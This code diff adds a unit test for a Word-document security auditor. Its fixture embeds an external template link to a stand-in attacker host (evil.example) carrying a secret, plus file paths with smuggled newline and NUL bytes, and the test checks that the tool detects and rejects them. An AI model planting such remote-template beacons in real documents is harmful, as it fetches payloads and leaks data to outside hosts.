@@ -190,6 +190,86 @@ class TestSophonOoxmlAuditPython(unittest.TestCase):
         audit_ooxml_bytes(vanish_flood)
         self.assertLess(time.perf_counter() - t0, 0.5)
 
+    def test_wave37_python_ooxml_sarif_210_summary_and_node_parity(self):
+        import json as _json
+        import pathlib as _pl
+        import subprocess as _sp
+        import tempfile as _tf
+        from sophon_pdf_audit import ooxml as _ooxml
+
+        repo_root = _pl.Path(__file__).resolve().parents[2]
+        leaky_bytes = _minimal_docx(
+            "<w:p><w:del><w:r><w:delText>CANARY-OOXML-99</w:delText></w:r></w:del></w:p>",
+            [
+                ("word/comments.xml", "<w:comments><w:comment w:id='1'><w:p><w:r><w:t>internal note</w:t></w:r></w:p></w:comment></w:comments>"),
+                ("docProps/core.xml", "<cp:coreProperties xmlns:dc='http://purl.org/dc/elements/1.1/'><dc:creator>Alice Internal</dc:creator></cp:coreProperties>"),
+                (
+                    "word/_rels/document.xml.rels",
+                    '<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/payload.dotm?secret=abc" TargetMode="External"/></Relationships>',
+                ),
+            ],
+        )
+
+        with _tf.TemporaryDirectory() as tmp:
+            td = _pl.Path(tmp)
+            leaky = td / "board memo.docx"
+            leaky.write_bytes(leaky_bytes)
+            empty_dir = td / "empty"
+            empty_dir.mkdir()
+
+            py_sarif = td / "py.sarif"
+            py_summary = td / "summary.md"
+            rc = _ooxml.main([
+                "--canary", "CANARY-OOXML-99",
+                "--sarif", str(py_sarif),
+                "--summary-file", str(py_summary),
+                str(leaky),
+            ])
+            self.assertEqual(rc, 1)
+            sarif = _json.loads(py_sarif.read_text(encoding="utf-8"))
+            self.assertEqual(sarif["version"], "2.1.0")
+            self.assertEqual(sarif["$schema"], "https://json.schemastore.org/sarif-2.1.0.json")
+            driver = sarif["runs"][0]["tool"]["driver"]
+            self.assertEqual(driver["name"], "sophon-ooxml-audit")
+            self.assertEqual([r["id"] for r in driver["rules"]], [f"SOPHON-OOXML-00{i}" for i in range(1, 7)])
+            py_rule_ids = sorted(res["ruleId"] for res in sarif["runs"][0]["results"])
+            self.assertEqual(py_rule_ids, ["SOPHON-OOXML-002", "SOPHON-OOXML-004", "SOPHON-OOXML-005", "SOPHON-OOXML-006"])
+            # Beacon URL query string must be redacted in SARIF message
+            beacon_msgs = [r["message"]["text"] for r in sarif["runs"][0]["results"] if r["ruleId"] == "SOPHON-OOXML-002"]
+            self.assertTrue(beacon_msgs and "secret=abc" not in beacon_msgs[0] and "https://evil.example" in beacon_msgs[0])
+            self.assertIn("board%20memo.docx", sarif["runs"][0]["results"][0]["locations"][0]["physicalLocation"]["artifactLocation"]["uri"])
+            self.assertIn("### Sophon OOXML Security & Outbound Leak Audit", py_summary.read_text(encoding="utf-8"))
+
+            # Cross-engine parity with Node CLI on identical DOCX bytes
+            node_sarif = td / "node.sarif"
+            nres = _sp.run(
+                ["node", str(repo_root / "bin" / "audit-ooxml.mjs"), "--canary", "CANARY-OOXML-99", "--sarif", str(node_sarif), str(leaky)],
+                capture_output=True,
+                text=True,
+                check=False,
+            )
+            self.assertEqual(nres.returncode, 1)
+            node_doc = _json.loads(node_sarif.read_text(encoding="utf-8"))
+            node_rule_ids = sorted(res["ruleId"] for res in node_doc["runs"][0]["results"])
+            self.assertEqual(py_rule_ids, node_rule_ids)
+
+            # --allow-empty writes valid empty SARIF 2.1.0 and exits 0
+            empty_sarif = td / "empty.sarif"
+            self.assertEqual(_ooxml.main(["--allow-empty", "--sarif", str(empty_sarif), str(empty_dir)]), 0)
+            self.assertEqual(_json.loads(empty_sarif.read_text(encoding="utf-8"))["runs"][0]["results"], [])
+
+            # Fail closed on CR/LF, NUL bytes, empty --sarif, abbreviated flags, and combined -h; accept case-insensitive --fail-on
+            self.assertEqual(_ooxml.main(["--sarif", "bad\npath.sarif", str(leaky)]), 2)
+            self.assertEqual(_ooxml.main(["--summary-file", "bad\rpath.md", str(leaky)]), 2)
+            self.assertEqual(_ooxml.main(["--sarif", "bad\x00path.sarif", str(leaky)]), 2)
+            self.assertEqual(_ooxml.main(["--summary-file", "bad\x00path.md", str(leaky)]), 2)
+            self.assertEqual(_ooxml.main(["bad\x00target.docx"]), 2)
+            self.assertEqual(_ooxml.main(["--sarif", "", str(leaky)]), 2)
+            self.assertEqual(_ooxml.main(["--sar", str(py_sarif), str(leaky)]), 2)
+            self.assertEqual(_ooxml.main(["--fail-on", "HIGH", str(leaky)]), 1)
+            self.assertEqual(_ooxml.main(["-h", str(leaky)]), 2)
+            self.assertEqual(_ooxml.main(["-h"]), 0)
+
 
 if __name__ == "__main__":
     unittest.main()
